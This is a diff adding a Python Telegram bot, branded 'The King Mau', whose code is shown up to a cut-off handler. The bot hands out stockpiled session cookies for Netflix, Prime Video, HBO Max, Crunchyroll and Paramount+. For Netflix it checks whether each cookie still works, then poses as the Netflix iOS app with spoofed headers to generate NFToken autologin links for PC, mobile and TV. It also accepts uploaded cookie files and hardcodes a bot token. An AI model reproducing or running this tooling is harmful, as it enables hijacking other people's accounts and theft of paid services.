@@ -1,0 +1,765 @@
+from modulo_paramount import registrar_modulo_paramount
+import os, time, asyncio, zipfile, io, re, html, random, requests
+from datetime import datetime
+from telegram import Update, InlineKeyboardButton, InlineKeyboardMarkup
+from telegram.constants import ParseMode
+from telegram.ext import ApplicationBuilder, CommandHandler, CallbackQueryHandler, ContextTypes, MessageHandler, filters
+from telegram.request import HTTPXRequest
+
+try:
+    from modulos import netflix, prime, hbo, crunchyroll, paramount, RUTAS_COOKIES
+except ImportError:
+    RUTAS_COOKIES = {
+        "netflix": "cookiesnetf/netflix.txt",
+        "prime": "cookiesprime/prime.txt",
+        "hbo": "cookieshbo/hbo.txt",
+        "crunchyroll": "cookiescrunch/crunchyroll.txt",
+        "paramount": "cookiesparam/paramount.txt"
+    }
+
+TOKEN = "9208516263:AAHIiBcTxtz0aS7towKALy37M0pSfOugY2g"
+ADMINS = [7540536474]
+WATERMARK = "Made By 👑 <b>The King Mau</b>"
+bot_activo, esperando_codigo = True, {}
+esperando_checker = {}
+activaciones_hoy = {}
+ARCHIVOS = RUTAS_COOKIES
+PLATS_SOLO_TV = {"prime", "hbo", "crunchyroll", "paramount"}
+NOMBRES_DISPLAY = {
+    "netflix": "🔴 Netflix",
+    "prime": "🎬 Prime Video",
+    "hbo": "🟣 HBO Max",
+    "crunchyroll": "🟠 Crunchyroll",
+    "paramount": "⛰️ Paramount+"
+}
+INFO_TV_PLATS = {
+    "netflix": {"titulo": "NETFLIX", "emoji": "🔴", "carpeta": "cookiesnetf", "cmd": "/tv", "ejemplo": "12345678"},
+    "prime": {"titulo": "PRIME VIDEO", "emoji": "🎬", "carpeta": "cookiesprime", "cmd": "/pv", "ejemplo": "A1B2C3"},
+    "hbo": {"titulo": "HBO MAX", "emoji": "🟣", "carpeta": "cookieshbo", "cmd": "/hb", "ejemplo": "123456"},
+    "crunchyroll": {"titulo": "CRUNCHYROLL", "emoji": "🟠", "carpeta": "cookiescrunch", "cmd": "/cr", "ejemplo": "262822"},
+    "paramount": {"titulo": "PARAMOUNT+", "emoji": "⛰️", "carpeta": "cookiesparam", "cmd": "/pa", "ejemplo": "654321"}
+}
+
+proxies_list = []
+USER_AGENT = (
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
+    "AppleWebKit/537.36 (KHTML, like Gecko) "
+    "Chrome/124.0.0.0 Safari/537.36"
+)
+
+def obtener_fichas(plat):
+    arc = ARCHIVOS.get(plat)
+    if not arc or not os.path.exists(arc): return []
+    with open(arc, "r", encoding="utf-8", errors="ignore") as f:
+        return [b.strip() for b in f.read().split("===") if b.strip()]
+
+def consumir_ficha(plat):
+    arc, fichas = ARCHIVOS.get(plat), obtener_fichas(plat)
+    if not fichas or not arc: return None
+    asig = fichas.pop(0)
+    with open(arc, "w", encoding="utf-8") as f:
+        for b in fichas: f.write(b + "\n===\n")
+    return asig
+
+def devolver_ficha(plat, f_txt):
+    arc, fichas = ARCHIVOS.get(plat), obtener_fichas(plat)
+    if not arc or not f_txt: return
+    fichas.insert(0, f_txt)
+    with open(arc, "w", encoding="utf-8") as f:
+        for b in fichas: f.write(b + "\n===\n")
+
+def guardar_en_cofre(plat, bloques):
+    arc = ARCHIVOS.get(plat)
+    if not arc or not bloques: return 0
+    carpeta = os.path.dirname(arc)
+    if carpeta: os.makedirs(carpeta, exist_ok=True)
+    limpios = [b.strip() for b in bloques if b and b.strip()]
+    if not limpios: return 0
+    prev = open(arc, "r", encoding="utf-8", errors="ignore").read().strip() if os.path.exists(arc) else ""
+    with open(arc, "w", encoding="utf-8") as f:
+        for b in limpios: f.write(b + "\n===\n")
+        if prev: f.write(prev + "\n===\n")
+    return len(limpios)
+
+def varrer_cofre_plat(plat):
+    arc = ARCHIVOS.get(plat)
+    if not arc or not os.path.exists(arc): return 0, 0
+    with open(arc, "r", encoding="utf-8", errors="ignore") as f: raw = f.read()
+    bloques_iniciales = [b.strip() for b in raw.split("===") if b.strip()]
+    antes, vistos, limpios = len(bloques_iniciales), set(), []
+    for b in bloques_iniciales:
+        lineas = [l.strip() for l in b.splitlines() if l.strip() and not l.strip().startswith("#")]
+        bloque_limpio = "\n".join(lineas).strip()
+        if len(bloque_limpio) >= 4 and bloque_limpio not in vistos:
+            vistos.add(bloque_limpio)
+            limpios.append(bloque_limpio)
+    carpeta = os.path.dirname(arc)
+    if carpeta: os.makedirs(carpeta, exist_ok=True)
+    with open(arc, "w", encoding="utf-8") as f:
+        for b in limpios: f.write(b + "\n===\n")
+    return antes, len(limpios)
+
+def parsear_bloques_txt(contenido):
+    texto = contenido.strip()
+    if not texto: return []
+    if "===" in texto: return [b.strip() for b in texto.split("===") if b.strip()]
+    return [line.strip() for line in texto.splitlines() if line.strip()]
+
+def es_codigo_falso(c, p):
+    c = c.replace(" ", "").replace("-", "").upper()
+    if len(c) < 4: return True
+    if len(c) > 0 and c == c[0] * len(c): return True
+    if any(s in c for s in ["12345", "23456", "34567", "QWERTY", "ABCDE", "121212", "ASDFG", "112233"]): return True
+    if p == "netflix" and (len(c) != 8 or not c.isdigit()): return True
+    return False
+
+def extraer_telemetria(ficha_texto):
+    datos = {"plan": "Premium Ultra HD", "pais": "GLOBAL", "calidad": "4K HDR", "pantallas": "4", "integridad": "Activa / Operativa"}
+    pm = re.search(r"(?:Plano|Plan|Subscription):\s*([^\n\r]+)", ficha_texto, re.IGNORECASE)
+    if pm: datos["plan"] = pm.group(1).strip()
+    pam = re.search(r"(?:País|Pais|Country):\s*([^\n\r]+)", ficha_texto, re.IGNORECASE)
+    if pam: datos["pais"] = pam.group(1).strip()
+    qm = re.search(r"(?:Calidad|Quality|Resolution):\s*([^\n\r]+)", ficha_texto, re.IGNORECASE)
+    if qm: datos["calidad"] = qm.group(1).strip()
+    sm = re.search(r"(?:Pantallas|Screens|Profiles):\s*([^\n\r]+)", ficha_texto, re.IGNORECASE)
+    if sm: datos["pantallas"] = sm.group(1).strip()
+    return datos
+
+def _extraer_cookies_ficha(ficha_texto):
+    cookies = {}
+    for m in re.finditer(r"\b(NetflixId|SecureNetflixId|nfvdid|OptanonConsent)\b\s*[:=]\s*([^\s;\"']+)", ficha_texto, re.IGNORECASE):
+        nombre = {"netflixid": "NetflixId", "securenetflixid": "SecureNetflixId", "nfvdid": "nfvdid", "optanonconsent": "OptanonConsent"}.get(m.group(1).lower(), m.group(1))
+        cookies[nombre] = m.group(2).strip()
+    for linea in ficha_texto.splitlines():
+        partes = linea.split("\t") if "\t" in linea else re.split(r"\s+", linea.strip())
+        if len(partes) >= 7:
+            nombre = {"netflixid": "NetflixId", "securenetflixid": "SecureNetflixId", "nfvdid": "nfvdid", "optanonconsent": "OptanonConsent"}.get(partes[5].strip().lower())
+            if nombre and nombre not in cookies:
+                cookies[nombre] = partes[6].strip()
+    return cookies if "NetflixId" in cookies else None
+
+def get_vault_cookies():
+    return obtener_fichas("netflix")
+
+def pick_cookie_candidate(excluded_files=None):
+    excluded = excluded_files or set()
+    fichas = obtener_fichas("netflix")
+    candidatos = [(idx, f) for idx, f in enumerate(fichas) if f not in excluded]
+    if not candidatos:
+        return None, None, None
+    idx, ficha = random.choice(candidatos)
+    cookies = _extraer_cookies_ficha(ficha)
+    return f"ficha_{idx + 1}", ficha, cookies
+
+def validate_cookie(cookies, proxy=None):
+    session = requests.Session()
+    session.cookies.update(cookies)
+    try:
+        r = session.get(
+            "https://www.netflix.com/account/membership",
+            headers={"User-Agent": USER_AGENT},
+            proxies=proxy,
+            timeout=4,
+            verify=False,
+        )
+        if r.status_code != 200:
+            return False, None, None
+        country_match = re.search(r'"currentCountry"\s*:\s*"([^"]+)"', r.text) or re.search(r'"countryOfSignup":\s*"([^"]+)"', r.text)
+        plan_match = re.search(r'"localizedPlanName"\s*:\s*"([^"]+)"', r.text)
+        return True, (country_match.group(1) if country_match else "Universal 🌍"), (plan_match.group(1) if plan_match else "Premium")
+    except Exception:
+        return False, None, None
+
+def consume_cookie_file(ficha_texto):
+    arc = ARCHIVOS.get("netflix")
+    if not arc or not ficha_texto:
+        return
+    fichas = obtener_fichas("netflix")
+    if ficha_texto in fichas:
+        fichas.remove(ficha_texto)
+        with open(arc, "w", encoding="utf-8") as f:
+            for b in fichas:
+                f.write(b + "\n===\n")
+
+TOKEN_API_URL = "https://ios.prod.ftl.netflix.com/iosui/user/15.48"
+TOKEN_QUERY_PARAMS = {
+    "appVersion": "15.48.1",
+    "config": '{"gamesInTrailersEnabled":"false","isTrailersEvidenceEnabled":"false","cdsMyListSortEnabled":"true","kidsBillboardEnabled":"true","addHorizontalBoxArtToVideoSummariesEnabled":"false","skOverlayTestEnabled":"false","homeFeedTestTVMovieListsEnabled":"false","baselineOnIpadEnabled":"true","trailersVideoIdLoggingFixEnabled":"true","postPlayPreviewsEnabled":"false","bypassContextualAssetsEnabled":"false","roarEnabled":"false","useSeason1AltLabelEnabled":"false","disableCDSSearchPaginationSectionKinds":["searchVideoCarousel"],"cdsSearchHorizontalPaginationEnabled":"true","searchPreQueryGamesEnabled":"true","kidsMyListEnabled":"true","billboardEnabled":"true","useCDSGalleryEnabled":"true","contentWarningEnabled":"true","videosInPopularGamesEnabled":"true","avifFormatEnabled":"false","sharksEnabled":"true"}',
+    "device_type": "NFAPPL-02-",
+    "esn": "NFAPPL-02-IPHONE8%3D1-PXA-02026U9VV5O8AUKEAEO8PUJETCGDD4PQRI9DEB3MDLEMD0EACM4CS78LMD334MN3MQ3NMJ8SU9O9MVGS6BJCURM1PH1MUTGDPF4S4200",
+    "idiom": "phone",
+    "iosVersion": "15.8.5",
+    "isTablet": "false",
+    "languages": "en-US",
+    "locale": "en-US",
+    "maxDeviceWidth": "375",
+    "model": "saget",
+    "modelType": "IPHONE8-1",
+    "odpAware": "true",
+    "path": '["account","token","default"]',
+    "pathFormat": "graph",
+    "pixelDensity": "2.0",
+    "progressive": "false",
+    "responseFormat": "json",
+}
+
+TOKEN_BASE_HEADERS = {
+    "User-Agent": "Argo/15.48.1 (iPhone; iOS 15.8.5; Scale/2.00)",
+    "x-netflix.request.attempt": "1",
+    "x-netflix.request.client.user.guid": "A4CS633D7VCBPE2GPK2HL4EKOE",
+    "x-netflix.context.profile-guid": "A4CS633D7VCBPE2GPK2HL4EKOE",
+    "x-netflix.request.routing": '{"path":"/nq/mobile/nqios/~15.48.0/user","control_tag":"iosui_argo"}',
+    "x-netflix.context.app-version": "15.48.1",
+    "x-netflix.argo.translated": "true",
+    "x-netflix.context.form-factor": "phone",
+    "x-netflix.context.sdk-version": "2012.4",
+    "x-netflix.client.appversion": "15.48.1",
+    "x-netflix.context.max-device-width": "375",
+    "x-netflix.context.ab-tests": "",
+    "x-netflix.tracing.cl.useractionid": "4DC655F2-9C3C-4343-8229-CA1B003C3053",
+    "x-netflix.client.type": "argo",
+    "x-netflix.client.ftl.esn": "NFAPPL-02-IPHONE8=1-PXA-02026U9VV5O8AUKEAEO8PUJETCGDD4PQRI9DEB3MDLEMD0EACM4CS78LMD334MN3MQ3NMJ8SU9O9MVGS6BJCURM1PH1MUTGDPF4S4200",
+    "x-netflix.context.locales": "en-US",
+    "x-netflix.argo.abtests": "",
+    "x-netflix.context.os-version": "15.8.5",
+    "x-netflix.request.client.context": '{"appState":"foreground"}',
+    "x-netflix.context.ui-flavor": "argo",
+    "x-netflix.argo.nfnsm": "9",
+    "x-netflix.context.pixel-density": "2.0",
+    "x-netflix.request.toplevel.uuid": "90AFE39F-ADF1-4D8A-B33E-528730990FE3",
+    "x-netflix.client.iosversion": "15.8.5",
+    "accept-language": "en-US;q=1",
+    "x-netflix.request.client.timezoneid": "Asia/Dhaka",
+}
+
+
+def generate_token_from_cookie(cookies, proxy=None):
+    netflix_id = cookies.get("NetflixId")
+    if not netflix_id:
+        return None, "No NetflixId found in cookie"
+
+    headers = dict(TOKEN_BASE_HEADERS)
+    headers["Cookie"] = f"NetflixId={netflix_id}"
+
+    try:
+        response = requests.get(
+            TOKEN_API_URL,
+            params=TOKEN_QUERY_PARAMS,
+            headers=headers,
+            proxies=proxy,
+            timeout=5,
+            verify=False,
+        )
+        response.raise_for_status()
+        data = response.json()
+
+        token_data = (
+            (((data.get("value") or {}).get("account") or {}).get("token") or {}).get("default")
+            or {}
+        )
+        token = token_data.get("token")
+        expires = token_data.get("expires")
+
+        if not token:
+            return None, "Dead cookie (no token generated)"
+
+        if isinstance(expires, int) and len(str(expires)) == 13:
+            expires //= 1000
+        date = datetime.fromtimestamp(expires).strftime("%Y-%m-%d") if expires else "N/A"
+
+        valid, country, plan = validate_cookie(cookies, proxy=proxy)
+
+        return {
+            "token": token,
+            "expires": date,
+            "country": country if country else "Unknown",
+            "plan": plan if plan else "Unknown",
+        }, None
+
+    except Exception as e:
+        return None, str(e)
+
+
+def count_vault_cookies():
+    return len(get_vault_cookies())
+
+
+def _procesar_nftoken_sincrono():
+    vault_count = count_vault_cookies()
+    if vault_count == 0:
+        return None, "😔 No hay cookies en el baúl (carpeta cookiesnetf vacía)."
+
+    error_msg = "Sin cookies válidas"
+    tried = set()
+
+    for intento in range(min(3, vault_count)):
+        filename, filepath, cookies = pick_cookie_candidate(excluded_files=tried)
+        if not filename:
+            break
+        tried.add(filepath)
+
+        if not cookies:
+            continue
+
+        proxy = random.choice(proxies_list) if proxies_list else None
+        print(f"[*] Probando cookie: {filename} (Intento {intento+1})")
+
+        valid, _, _ = validate_cookie(cookies, proxy=proxy)
+        if not valid:
+            print(f"[!] Cookie muerta o inválida: {filename}")
+            continue
+
+        token_data, error = generate_token_from_cookie(cookies, proxy=proxy)
+        if token_data:
+            consume_cookie_file(filepath)
+            print(f"[+] ¡Token generado con éxito usando {filename}!")
+            return token_data, None
+
+        error_msg = error
+        print(f"[!] Error generando token con {filename}: {error}")
+
+    return None, error_msg
+
+
+async def gen_nftoken_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    query = update.callback_query
+    chat_id = query.message.chat.id
+    message_id = query.message.message_id
+
+    await context.bot.edit_message_text(
+        chat_id=chat_id,
+        message_id=message_id,
+        text="🔐 <b>Generando acceso NFToken...</b> ⚙️",
+        parse_mode=ParseMode.HTML,
+    )
+
+    result, error_msg = await asyncio.to_thread(_procesar_nftoken_sincrono)
+
+    if result:
+        token = result["token"]
+        nombre_user = html.escape(query.from_user.first_name if query.from_user and query.from_user.first_name else "Usuario")
+        pais = html.escape(str(result.get("country", "Universal 🌍")))
+        plan = html.escape(str(result.get("plan", "Premium")))
+        vence = html.escape(str(result.get("expires", "N/A")))
+
+        pc_url = f"https://netflix.com/?nftoken={token}"
+        mobile_url = f"https://netflix.com/unsupported?nftoken={token}"
+        tv_url = f"https://netflix.com/tv2?nftoken={token}"
+
+        texto = (
+            f"🎉🍿 <b>¡FELICIDADES {nombre_user}! NFTOKEN GENERADO</b> 🍿🎉\n"
+            "====================================\n"
+            "👤 <b>Generado por:</b> 👑 <b>The King Mau</b>\n"
+            f"🌍 <b>Región:</b> <code>{pais}</code>\n"
+            f"💎 <b>Tipo de cuenta / Plan:</b> <code>{plan}</code>\n"
+            f"📅 <b>Vencimiento:</b> <code>{vence}</code>\n\n"
+            "╔══════════════════════════════════╗\n"
+            "💻 <b>PC LOGIN</b>\n"
+            "====================================\n"
+            f"<code>{html.escape(pc_url)}</code>\n"
+            "╚══════════════════════════════════╝\n\n"
+            "╔══════════════════════════════════╗\n"
+            "📱 <b>MOBILE LOGIN</b>\n"
+            "====================================\n"
+            f"<code>{html.escape(mobile_url)}</code>\n"
+            "╚══════════════════════════════════╝\n\n"
+            "╔══════════════════════════════════╗\n"
+            "📺 <b>TV LOGIN</b>\n"
+            "====================================\n"
+            f"<code>{html.escape(tv_url)}</code>\n"
+            "╚══════════════════════════════════╝\n\n"
+            f"<i>{WATERMARK}</i>"
+        )
+
+        keyboard = InlineKeyboardMarkup(
+            [
+                [
+                    InlineKeyboardButton("💻 Abrir en PC", url=pc_url),
+                    InlineKeyboardButton("📱 Móvil", url=mobile_url),
+                ],
+                [InlineKeyboardButton("📺 Activar en TV", url=tv_url)],
+                [
+                    InlineKeyboardButton("🔄 Generar otro", callback_data="accion_nftoken"),
+                    InlineKeyboardButton("🔙 Menú Principal", callback_data="menu"),
+                ],
+            ]
+        )
+
+        await context.bot.edit_message_text(
+            chat_id=chat_id,
+            message_id=message_id,
+            text=texto,
+            parse_mode=ParseMode.HTML,
+            reply_markup=keyboard,
+            disable_web_page_preview=True,
+        )
+    else:
+        texto = (
+            "⚠️ <b>No se pudo generar el NFToken</b>\n"
+            "━━━━━━━━━━━━━━━━━━━━━━\n"
+            f"📌 <b>Motivo:</b> <code>{html.escape(str(error_msg))}</code>"
+        )
+        keyboard = InlineKeyboardMarkup(
+            [
+                [InlineKeyboardButton("🔄 Reintentar", callback_data="accion_nftoken")],
+                [InlineKeyboardButton("🔙 Volver a Netflix", callback_data="panel_netflix")],
+            ]
+        )
+        await context.bot.edit_message_text(
+            chat_id=chat_id,
+            message_id=message_id,
+            text=texto,
+            parse_mode=ParseMode.HTML,
+            reply_markup=keyboard,
+        )
+
+def texto_activacion_tv(plat):
+    info = INFO_TV_PLATS.get(plat, {"titulo": plat.upper(), "emoji": "📺", "carpeta": f"cookies{plat}", "cmd": "/tv", "ejemplo": "123456"})
+    return (
+        f"⚡ <b>THE KING MAU • ACTIVAR {info['titulo']} (COOKIES)</b>\n"
+        "━━━━━━━━━━━━━━━━━━━━\n"
+        f"┌─ {info['emoji']} <b>Activación {info['titulo'].title()} TV (Cookies)</b>\n"
+        f"│ 🍪 Activación utilizando cookies del bot (<code>{info['carpeta']}</code>).\n"
+        "│ 📺 Envía el código que aparece en tu Smart TV.\n"
+        f"│ 💡 <i>Ejemplo: <code>{info['ejemplo']}</code> o usa <code>{info['cmd']} {info['ejemplo']}</code></i>\n"
+        "└───────────────────────\n\n"
+        "<i>Aguardando o envio do código no chat...</i>"
+    )
+
+def teclado_activacion_tv(plat):
+    volver_cb = "smarttv_menu" if plat != "netflix" else "panel_netflix"
+    return InlineKeyboardMarkup([
+        [InlineKeyboardButton("🚫 Cancelar Operación", callback_data="cancelar_codigo")],
+        [InlineKeyboardButton("⬅️ Volver", callback_data=volver_cb)]
+    ])
+
+async def tarea_limpieza(app):
+    try:
+        while True:
+            await asyncio.sleep(30)
+            ahora, exp = time.time(), []
+            for uid, d in esperando_codigo.items():
+                if ahora - d["tiempo"] > 300:
+                    devolver_ficha(d["plataforma"], d["ficha"])
+                    exp.append(uid)
+            for uid in exp:
+                esperando_codigo.pop(uid, None)
+                try: await app.bot.send_message(chat_id=uid, text="⏱️ <b>Tempo expirado</b>", parse_mode="HTML")
+                except Exception: pass
+    except asyncio.CancelledError: pass
+
+async def post_init(application):
+    imprimir_panel_termux()
+    asyncio.create_task(tarea_limpieza(application))
+
+def imprimir_panel_termux():
+    pass
+    R, C, M, AM, V, AZ, B = '\033[91m','\033[96m','\033[95m','\033[93m','\033[92m','\033[94m','\033[1m'
+    print(f"{R}================================================================\033[0m\n{B}               ⚡ BOT-PANEL : The_king_Mau_bot ⚡\033[0m\n{R}================================================================\033[0m\n PLATAFORMA    | CARPETA / ORIGEN    | COOKIES | ESTADO\n----------------------------------------------------------------")
+    plats = [("Netflix", "cookiesnetf", "netflix", R), ("Prime Video", "cookiesprime", "prime", C), ("HBO Max", "cookieshbo", "hbo", M), ("Crunchyroll", "cookiescrunch", "crunchyroll", AM), ("Paramount+", "cookiesparam", "paramount", AZ)]
+    for n, c, k, col in plats:
+        t = len(obtener_fichas(k)) if k in ARCHIVOS else 0
+        e = f"{V}🟢 Activo\033[0m" if t > 0 else f"{R}🔴 Vacío\033[0m"
+        print(f" {col}{n.ljust(13)}\033[0m | {c.ljust(19)} | {str(t).ljust(7)} | {e}")
+    print(f"{R}================================================================\033[0m\n[*] Bot started! Press Ctrl+C to stop.\n")
+
+def generar_texto_menu(nombre, uid=None):
+    estado_motor = "[ONLINE 🟢]" if bot_activo else "[PAUSADO 🔴]"
+    hoy = activaciones_hoy.get(uid, 0) if uid is not None else 0
+    return (
+        "⚡ <b>THE KING MAU • CORE SYSTEM</b>\n"
+        "┌─ ✦ <b>ESTADO DE LA SESIÓN</b>\n"
+        f"│ • Operador: <b>{nombre}</b>\n"
+        f"│ • Activaciones Hoy: <b>{hoy}</b>\n"
+        "│ • Motor de Activación: Core v4.5\n"
+        f"│ {estado_motor}\n"
+        "└───────────────────────\n\n"
+        "<i>Selecciona un módulo operativo a continuación:</i>"
+    )
+
+def generar_teclado():
+    return InlineKeyboardMarkup([
+        [InlineKeyboardButton("⚡ ACTIVAR SMART TV ›", callback_data="smarttv_menu")],
+        [InlineKeyboardButton("🔍 BOT CHECKER ›", callback_data="checker_main"), InlineKeyboardButton("🍪 COFRE PRIVADO ›", callback_data="cofre_main")],
+        [InlineKeyboardButton("🔄 Actualizar", callback_data="actualizar_menu")]
+    ])
+
+def texto_smarttv_menu():
+    lineas = [f"• {NOMBRES_DISPLAY[k]}: <b>{len(obtener_fichas(k))}</b>" for k in NOMBRES_DISPLAY]
+    return (
+        "⚡ <b>THE KING MAU • SMART TV</b>\n"
+        "━━━━━━━━━━━━━━━━━━━━\n"
+        "┌─ 📦 <b>STOCK DISPONIBLE</b>\n│ "
+        + "\n│ ".join(lineas)
+        + "\n└───────────────────────\n\n"
+        "<i>Elige un servicio abajo para enviar el código:</i>"
+    )
+
+def kb_smarttv_menu():
+    return InlineKeyboardMarkup([
+        [InlineKeyboardButton("🔴 ACTIVAR NETFLIX", callback_data="panel_netflix")],
+        [InlineKeyboardButton("🎬 ACTIVAR PRIME VIDEO", callback_data="panel_prime")],
+        [InlineKeyboardButton("🟣 ACTIVAR HBO MAX", callback_data="panel_hbo")],
+        [InlineKeyboardButton("🟠 ACTIVAR CRUNCHYROLL", callback_data="panel_crunchyroll")],
+        [InlineKeyboardButton("⛰️ ACTIVAR PARAMOUNT+", callback_data="panel_paramount")],
+        [InlineKeyboardButton("⬅️ Volver a la Terminal", callback_data="menu")]
+    ])
+
+def kb_cofre():
+    return InlineKeyboardMarkup([
+        [InlineKeyboardButton("🔴 Netflix", callback_data="det_netflix"), InlineKeyboardButton("🎬 Prime Video", callback_data="det_prime")],
+        [InlineKeyboardButton("🟣 HBO Max", callback_data="det_hbo"), InlineKeyboardButton("🟠 Crunchyroll", callback_data="det_crunchyroll")],
+        [InlineKeyboardButton("⛰️ Paramount+", callback_data="det_paramount")],
+        [InlineKeyboardButton("⬅️ Retornar ao Terminal", callback_data="menu")]
+    ])
+
+def kb_det(p):
+    return InlineKeyboardMarkup([[InlineKeyboardButton("✅ Varrer Agora", callback_data=f"varrer_{p}"), InlineKeyboardButton("💻 Terminal", callback_data="menu")]])
+
+def kb_checker():
+    return InlineKeyboardMarkup([[InlineKeyboardButton("📄 Verificar TXT / Cookies", callback_data="checker_verif"), InlineKeyboardButton("🔙 Menú Principal", callback_data="menu")]])
+
+def kb_checker_plats():
+    return InlineKeyboardMarkup([
+        [InlineKeyboardButton("🔴 Netflix", callback_data="chkplat_netflix"), InlineKeyboardButton("🎬 Prime Video", callback_data="chkplat_prime")],
+        [InlineKeyboardButton("🟣 HBO Max", callback_data="chkplat_hbo"), InlineKeyboardButton("🟠 Crunchyroll", callback_data="chkplat_crunchyroll")],
+        [InlineKeyboardButton("⛰️ Paramount+", callback_data="chkplat_paramount"), InlineKeyboardButton("🔙 Volver", callback_data="checker_main")]
+    ])
+
+def kb_netflix_central():
+    return InlineKeyboardMarkup([
+        [InlineKeyboardButton("📺 ACTIVAR SMART TV (CÓDIGO)", callback_data="btn_netflix")],
+        [
+            InlineKeyboardButton("📱 SESIÓN MÓVIL", callback_data="nf_modo_movil"),
+            InlineKeyboardButton("💻 SESIÓN PC", callback_data="nf_modo_pc")
+        ],
+        [
+            InlineKeyboardButton("🖥️ SESIÓN TV URL", callback_data="nf_modo_tv"),
+            InlineKeyboardButton("🔑 SOLO TOKEN PRO", callback_data="nf_modo_token")
+        ],
+        [InlineKeyboardButton("📊 TELEMETRÍA DE CUENTA", callback_data="telemetria_netflix")],
+        [InlineKeyboardButton("⬅️ Volver a Smart TV", callback_data="smarttv_menu")],
+        [InlineKeyboardButton("🏠 Terminal Principal", callback_data="menu")]
+    ])
+
+def texto_netflix_central():
+    return (
+        "⚡ <b>THE KING MAU • NETFLIX CENTRAL</b> ⚡\n"
+        "━━━━━━━━━━━━━━━━━━━━\n"
+        "┌─ 🔴 <b>PAINEL OPERACIONAL NETFLIX</b>\n"
+        "│ • Smart TV: ativação direta via código numérico\n"
+        "│ • Token Pro: injeção para extensão de navegador\n"
+        "│ • Autologin: link de sessão única para Celular / PC\n"
+        "│ • Telemetria: consulta de plano, telas e integridade\n"
+        "└───────────────────────\n\n"
+        "<i>Selecione o protocolo desejado abaixo:</i>"
+    )
+
+async def start(update, context):
+    u = update.effective_user
+    nom = u.first_name if u else "Usuario"
+    uid = u.id if u else None
+    if uid is not None:
+        esperando_checker.pop(uid, None)
+    txt = generar_texto_menu(nom, uid)
+    if update.callback_query:
+        try:
+            await update.callback_query.answer()
+            await update.callback_query.edit_message_text(text=txt, reply_markup=generar_teclado(), parse_mode="HTML")
+        except Exception: pass
+    else: await update.message.reply_text(text=txt, reply_markup=generar_teclado(), parse_mode="HTML")
+
+async def iniciar_flujo_tv(update, plat):
+    q = update.callback_query
+    u = update.effective_user
+    if not bot_activo or len(obtener_fichas(plat)) == 0:
+        return await q.answer("⚠️ ¡STOCK AGOTADO!", show_alert=True)
+    try: await q.answer()
+    except Exception: pass
+    f = consumir_ficha(plat)
+    esperando_codigo[u.id] = {"plataforma": plat, "ficha": f, "tiempo": time.time()}
+    imprimir_panel_termux()
+    return await q.edit_message_text(texto_activacion_tv(plat), reply_markup=teclado_activacion_tv(plat), parse_mode="HTML")
+
+async def manejar_botones(update, context):
+    global bot_activo
+    q, u = update.callback_query, update.effective_user
+    data, nom = q.data, u.first_name if u else "Usuario"
+    async def safe_answer():
+        try: await q.answer()
+        except Exception: pass
+
+    if data in ["actualizar_menu", "cancelar_codigo", "start", "menu", "smarttv_menu"] or data.startswith("panel_"):
+        esperando_checker.pop(u.id, None)
+        if u.id in esperando_codigo:
+            esperando_codigo.pop(u.id)
+            imprimir_panel_termux()
+        if data in ["actualizar_menu", "cancelar_codigo", "start", "menu"]:
+            await safe_answer()
+            return await q.edit_message_text(text=generar_texto_menu(nom, u.id), reply_markup=generar_teclado(), parse_mode="HTML")
+        if data == "smarttv_menu":
+            await safe_answer()
+            return await q.edit_message_text(text=texto_smarttv_menu(), reply_markup=kb_smarttv_menu(), parse_mode="HTML")
+
+    if data in ["nf_modo_movil", "nf_modo_pc", "nf_modo_tv", "nf_modo_token", "gen_nftoken", "token_netflix", "movil_netflix", "pc_netflix", "accion_nftoken"]:
+        return await gen_nftoken_callback(update, context)
+
+    if data == "checker_main":
+        esperando_checker.pop(u.id, None)
+        await safe_answer()
+        return await q.edit_message_text(f"🚀 TheKingMauChecker 🚀\n👋 ¡Hola, {nom}!\n\nEnvía un archivo <b>.txt</b>, <b>.cookie</b> o <b>.zip</b> para analizar y cargar.", reply_markup=kb_checker(), parse_mode="HTML")
+    if data == "checker_verif":
+        await safe_answer()
+        return await q.edit_message_text("Selecciona la plataforma destino para leer tu archivo <b>.txt</b>:", reply_markup=kb_checker_plats(), parse_mode="HTML")
+    if data.startswith("chkplat_"):
+        plat_chk = data.split("_")[1]
+        esperando_checker[u.id] = plat_chk
+        await safe_answer()
+        kb_c = InlineKeyboardMarkup([[InlineKeyboardButton("🔙 Cancelar", callback_data="checker_main")]])
+        return await q.edit_message_text(f"📥 Checker listo para <b>{plat_chk.upper()}</b>.\nEnvía ahora tu archivo <b>.txt</b> (o .cookie / .zip).", reply_markup=kb_c, parse_mode="HTML")
+    if data == "cofre_main":
+        await safe_answer()
+        return await q.edit_message_text("╭ 🔓 ESTOQUE DO SEU COFRE\nPESSOAL", reply_markup=kb_cofre())
+    if data.startswith("det_"):
+        p_det = data.split("_")[1].lower()
+        cant = len(obtener_fichas(p_det))
+        await safe_answer()
+        return await q.edit_message_text(f"⚡ THE KING MAU • COFRE : <b>{p_det.upper()}</b>\n\n📦 Activos en el cofre: <b>{cant}</b>\nPulsa <b>Varrer Agora</b> para depurar duplicados y basura.", reply_markup=kb_det(p_det), parse_mode="HTML")
+    if data.startswith("varrer_"):
+        p_var = data.split("_")[1].lower()
+        antes, despues = varrer_cofre_plat(p_var)
+        eliminados = max(0, antes - despues)
+        imprimir_panel_termux()
+        await q.answer(f"🧹 {p_var.upper()}: {antes} -> {despues} (-{eliminados})", show_alert=True)
+        return await q.edit_message_text(f"🧹 <b>Varredura Concluída ({p_var.upper()})</b>\n\n• Antes: <b>{antes}</b>\n• Eliminados / Duplicados: <b>{eliminados}</b>\n• Activos ahora: <b>{despues}</b>", reply_markup=kb_det(p_var), parse_mode="HTML")
+
+    if data.startswith("panel_"):
+        p = data.replace("panel_", "").lower()
+        if p in PLATS_SOLO_TV:
+            return await iniciar_flujo_tv(update, p)
+        if p == "netflix":
+            if not bot_activo or len(obtener_fichas("netflix")) == 0:
+                return await q.answer("⚠️ ¡STOCK AGOTADO!", show_alert=True)
+            await safe_answer()
+            return await q.edit_message_text(texto_netflix_central(), reply_markup=kb_netflix_central(), parse_mode="HTML")
+
+    if data == "telemetria_netflix":
+        fichas = obtener_fichas("netflix")
+        if not fichas: return await q.answer("⚠️ ¡STOCK AGOTADO!", show_alert=True)
+        await safe_answer()
+        tel = extraer_telemetria(fichas[0])
+        txt_tel = (
+            "⚡ <b>THE KING MAU • NETFLIX CENTRAL</b> ⚡\n"
+            "━━━━━━━━━━━━━━━━━━━━\n"
+            "ℹ️ <b>TELEMETRIA DA CONTA (COFRE)</b>\n"
